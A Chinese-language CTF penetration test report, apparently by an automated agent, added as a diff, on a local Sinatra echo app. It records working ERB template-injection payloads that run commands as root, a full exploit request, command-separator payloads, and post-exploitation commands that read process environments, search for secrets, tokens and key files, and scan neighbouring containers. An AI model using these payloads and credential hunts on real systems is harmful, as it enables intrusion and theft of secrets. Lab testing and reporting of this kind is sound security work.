@@ -1,0 +1,252 @@
+# Sinatra 回显型 Web 应用渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 目标信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:4567/ |
+| 应用名称 | RepeatMePlease |
+| 技术栈 | Ruby 3.1.2 / Sinatra / Puma 6.4.2 |
+| 运行环境 | Docker 容器, RACK_ENV=development |
+| 任务目标 | 渗透测试获取 CTF flag |
+
+### 1.2 执行计划
+
+覆盖四条攻击链：命令注入、SSTI 服务端模板注入、验证绕过、信息泄露。按优先级排序执行，每步保留完整可复现证据。
+
+---
+
+## 2. 子任务执行详情
+
+### 2.1 子任务 1-1：入口定位与输入格式确认
+
+**状态：已完成 (PASS)**
+
+通过 simple_crawler 和 do_http_request 对目标进行初步探测，确认：
+
+- `GET /` 返回 200，页面包含 Bootstrap 表单
+- `POST /generate` 可达，Content-Type 为 `application/x-www-form-urlencoded`
+- 参数名：`sentence`（文本字段）和 `number`（整数字段，客户端限制 max 200）
+- 回显格式：`<p>{sentence}</p>` 重复 `{number}` 次
+- 前端 JavaScript 验证：正则 `/^[a-zA-Z0-9\s]+$/` 限制 sentence 仅允许字母、数字、空格
+
+### 2.2 子任务 1-2-1：命令分隔符基线测试
+
+**状态：已完成 (FAIL - 命令注入不存在)**
+
+使用 batch_do_http_request 对 POST /generate 的 sentence 参数批量测试 6 个命令分隔符 payload：
+
+| Payload | 状态码 | 响应结果 | 判定 |
+|---------|--------|----------|------|
+| `hello;id` | 200 | `<p>hello;id</p>` 原样回显 | FAIL |
+| `hello\|id` | 200 | `<p>hello|id</p>` 原样回显 | FAIL |
+| `hello&&id` | 200 | `<p>hello&&id</p>` 原样回显 | FAIL |
+| `hello\|\|id` | 200 | `<p>hello||id</p>` 原样回显 | FAIL |
+| `` hello`id` `` | 200 | `<p>hello`id`</p>` 原样回显 | FAIL |
+| `hello$(id)` | 200 | `<p>hello$(id)</p>` 原样回显 | FAIL |
+
+**结论**：服务端未实施与前端相同的字符过滤（特殊字符被接受并回显），但输入未经过 shell 命令执行链路。命令注入假设 H1/H3 证伪。
+
+### 2.3 子任务 1-3：SSTI 漏洞验证
+
+**状态：已完成 (PASS - ERB SSTI 确认，升级为 RCE)**
+
+7 个测试点结果：
+
+| 测试点 | Payload | 结果 | 判定 |
+|--------|---------|------|------|
+| 1 | `<%= 7*7 %>` | 响应包含 `49` | **PASS** |
+| 2 | `{{7*7}}` | 原样回显，未求值 | FAIL |
+| 3 | `${7*7}` | 原样回显，未求值 | FAIL |
+| 4 | `#{7*7}` | 原样回显，未求值 | FAIL |
+| 5 | `` <%= `id` %> `` | 返回 `uid=0(root) gid=0(root) groups=0(root)` | **PASS** |
+| 6 | `<%= IO.popen('id').read %>` | 返回 root 身份 | **PASS** |
+| 7 | `<%= system('id') %>` | 仅返回 `true`（stdout 未捕获） | 部分生效 |
+
+**根因确认**：通过 SSTI 读取 /app/app.rb 源码，确认漏洞代码为：
+
+```ruby
+post '/generate' do
+  sentence = params[:sentence]
+  number = params[:number].to_i
+  @output = (1..number).map do
+    template = ERB.new("#{sentence}")
+    template.result(binding)
+  end
+  erb :result
+end
+```
+
+用户输入被直接作为 ERB 模板渲染，构成完整的 SSTI 到 RCE 利用链，执行身份为 root。
+
+**附加发现**：
+- Sinatra 调试模式开启（RACK_ENV=development），异常输入返回 500 完整 Ruby 堆栈跟踪
+- 源码确认无额外路由，仅 index 和 result 两个 ERB 模板
+
+### 2.4 子任务 1-4：利用 RCE 搜索 flag 文件（主路径）
+
+**状态：已完成 (FAIL - 7 步全部否定)**
+
+通过已确认的 ERB SSTI RCE（root 权限）执行 7 个搜索步骤：
+
+| 步骤 | 命令 | 结果 |
+|------|------|------|
+| 1 | `cat /app/Dockerfile` | 确认 flag 机制：`ARG FLAG` -> `ENV FLAG=${FLAG}` -> `RUN echo $FLAG > /app/flag.txt` |
+| 2 | `cat /proc/1/environ \| tr '\0' '\n'` | 仅含 `tcp://0.0.0.0:4567) [app]`，无 flag |
+| 3 | `find / -name '.*' -type f \| grep -v proc` | 无隐藏 flag 文件 |
+| 4 | `cat /entrypoint.sh; cat /start.sh; ls /etc/init.d/` | 启动脚本不存在，仅有系统默认服务 |
+| 5 | `env \| grep -iE 'CTF\|KEY\|SECRET\|TOKEN\|FLAG'` | `FLAG=`（空值） |
+| 6 | `ls /tmp; ls /dev/shm` | 空目录 |
+| 7 | `ls -la /app/; cat /app/Gemfile` | flag.txt 为 1 字节（空换行符）；Gemfile 仅含 sinatra + puma |
+
+**结论**：容器内标准文件系统与进程环境中不存在 flag 字符串。
+
+### 2.5 子任务 1-5：利用 RCE 搜索 flag 文件（备选路径）
+
+**状态：已完成 (FAIL - 全部否定)**
+
+扩展搜索范围，执行 6 个定义步骤及多项补充探测：
+
+| 测试项 | 命令/方法 | 结果 |
+|--------|-----------|------|
+| 递归搜索 flag 字符串 | `grep -r 'flag{' /etc /var /usr /opt /root /home /run /srv` | 空 |
+| 文件名字搜索 | `find / -maxdepth 3 \( -name 'flag*' -o -name '*flag*' -o -name '*secret*' -o -name '*key*' \)` | 空 |
+| 进程内存映射 | `cat /proc/self/maps` | 标准映射 |
+| 进程列表 | `ps aux` | 仅 puma 单进程 |
+| 日志目录 | `ls -la /var/log/` | 标准系统日志，无 flag |
+| Ruby ENV 读取 | ERB 控制流 `<% ENV.each do \|k,v| %><%= k %>=<%= v %><% end %>` | 12 项环境变量，FLAG= 为空 |
+| env base64 交叉验证 | `` env \| base64 `` 解码 | 与 ENV 控制流读取一致 |
+| 同网络邻居探测 | curl 扫描 172.18.0.1/.3/.4/.5:4567 | 仅网关响应，无邻居容器 |
+| Docker socket | `ls /var/run/docker.sock` | 不存在 |
+| /proc/1/fd | `ls -la /proc/1/fd/` | 标准 fd，fd 5 -> /app/app.rb |
+| Overlay 挂载 | `cat /proc/mounts` | lowerdir 为宿主机路径，容器内不可达 |
+| app.rb 完整读取 | `File.read('/app/app.rb').lines[88..].join` | result 模板确认无 flag 引用 |
+| /etc/hosts | `cat /etc/hosts` | 容器 IP 172.18.0.2，hostname 662399a79505 |
+| /etc/resolv.conf | `cat /etc/resolv.conf` | Docker 内部 DNS 127.0.0.11 |
+| /usr /etc flag 文件搜索 | `find /usr /etc -maxdepth 4 -name 'flag*'` | 仅系统库文件 |
+
+**根本原因确认**：Dockerfile 中 `ARG FLAG` 在构建时未传入有效值，导致 `echo $FLAG > /app/flag.txt` 写入空换行符，`ENV FLAG=${FLAG}` 设置为空字符串。
+
+### 2.6 子任务 1-6：漏洞总结与证据归档
+
+**状态：已完成**
+
+通过 cybersecurity-risk 工具归档 2 条风险记录：
+
+1. **ERB SSTI -> root RCE** (Severity: HIGH, Type: rce)
+2. **Sinatra 调试模式信息泄露** (Severity: MIDDLE, Type: info-exposure)
+
+---
+
+## 3. 已确认漏洞详情
+
+### 3.1 ERB 服务端模板注入导致 Root 权限远程代码执行
+
+| 字段 | 内容 |
+|------|------|
+| 目标 URL | http://127.0.0.1:4567/generate |
+| HTTP 方法 | POST |
+| 风险类型 | SSTI -> RCE |
+| 严重等级 | HIGH |
+| 触发参数 | sentence |
+| 触发 Payload | `` <%= `id` %> `` |
+
+**完整请求：**
+
+```http
+POST /generate HTTP/1.1
+Host: 127.0.0.1:4567
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0
+
+sentence=%3C%25%3D+%60id%60+%25%3E&number=1
+```
+
+**完整响应（关键部分）：**
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+
+...
+<div class="card-body">
+    <p>uid=0(root) gid=0(root) groups=0(root)</p>
+    <hr>
+</div>
+...
+```
+
+**绕过手法说明**：前端 JavaScript 正则 `/^[a-zA-Z0-9\s]+$/` 仅在客户端生效，通过直接构造 HTTP POST 请求完全绕过，服务端对输入无任何过滤。
+
+### 3.2 Sinatra 开发模式开启导致完整堆栈信息泄露
+
+| 字段 | 内容 |
+|------|------|
+| 目标 URL | http://127.0.0.1:4567/ |
+| HTTP 方法 | POST (任意触发异常的输入) |
+| 风险类型 | info-exposure |
+| 严重等级 | MIDDLE |
+| 触发条件 | RACK_ENV=development，输入导致 Ruby 异常 |
+
+**泄露内容**：500 响应包含完整 Ruby backtrace、源文件绝对路径（/app/app.rb）、ERB 模板引擎内部调用链（erb.rb 各行号）、局部变量名与值。
+
+---
+
+## 4. 否定结论
+
+| 假设编号 | 假设内容 | 测试结果 | 证据 |
+|----------|----------|----------|------|
+| H1 | 标准命令分隔符可触发注入 | 证伪 | 6 种分隔符均仅回显不执行 |
+| H3 | 输入经过 shell 命令调用链 | 证伪 | 源码确认仅 ERB 渲染，无 system/exec 调用 |
+| H4 | 通用模板语法生效 | 证伪 | {{7*7}}、${7*7}、#{} 均不生效，仅 ERB 生效 |
+| H5 | 信息泄露路径可获取 flag | 证伪 | 调试模式开启但暴露内容中无 flag |
+
+---
+
+## 5. Flag 获取状态
+
+**结果：未获取**
+
+容器内文件系统、进程环境、网络邻居中均不存在 flag 字符串。根本原因为部署时 Dockerfile 的 `ARG FLAG` 构建参数未传入有效值。验证证据：
+
+- `/app/flag.txt`：1 字节（仅 `\n`），base64 编码为 `Cg==`
+- `FLAG` 环境变量：存在但值为空字符串
+- 同 Docker 网络无其他容器持有 flag
+- 全文件系统递归搜索无 `flag{` 或 `ctf{` 格式字符串
+
+---
+
+## 6. 修复建议
+
+1. **禁止将用户输入直接作为 ERB 模板渲染**。若需模板功能，使用 ERB 白名单模式或沙箱化执行。
+2. **生产环境关闭调试模式**。设置 `RACK_ENV=production` 避免堆栈信息泄露。
+3. **服务端实施输入验证**。前端校验不可作为安全边界，需在服务端对 sentence 参数实施严格的字符白名单过滤。
+4. **最小权限运行容器**。避免以 root 身份运行应用进程，降低 RCE 影响范围。
+
+---
+
+## 7. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 子任务总数 | 6 |
+| 工具调用总次数 | 21 |
+| 工具调用成功率 | 100% |
+| 已确认漏洞数 | 2 |
+| 风险记录归档数 | 2 |
+| 执行时间 | 2026-12-04 16:31 - 16:59 (约 28 分钟) |
+
+---
+
+## 8. 参考文件
+
+详细执行数据见以下工作区文件：
+
+- `task_1_1_entry_point_identification_result_summary.txt` - 入口定位详细记录
+- `task_1_2_1_cmd_separator_baseline_result_summary.txt` - 命令注入测试详细记录
+- `task_1_3_ssti_verification_result_summary.txt` - SSTI 验证详细记录
+- `task_1_4_利用rce搜索flag文件_result_summary.txt` - Flag 搜索主路径详细记录
+- `task_1_5_利用rce搜索flag文件备选路径_result_summary.txt` - Flag 搜索备选路径详细记录
+- `task_1_6_evidence_summary_result_summary.txt` - 证据归档详细记录
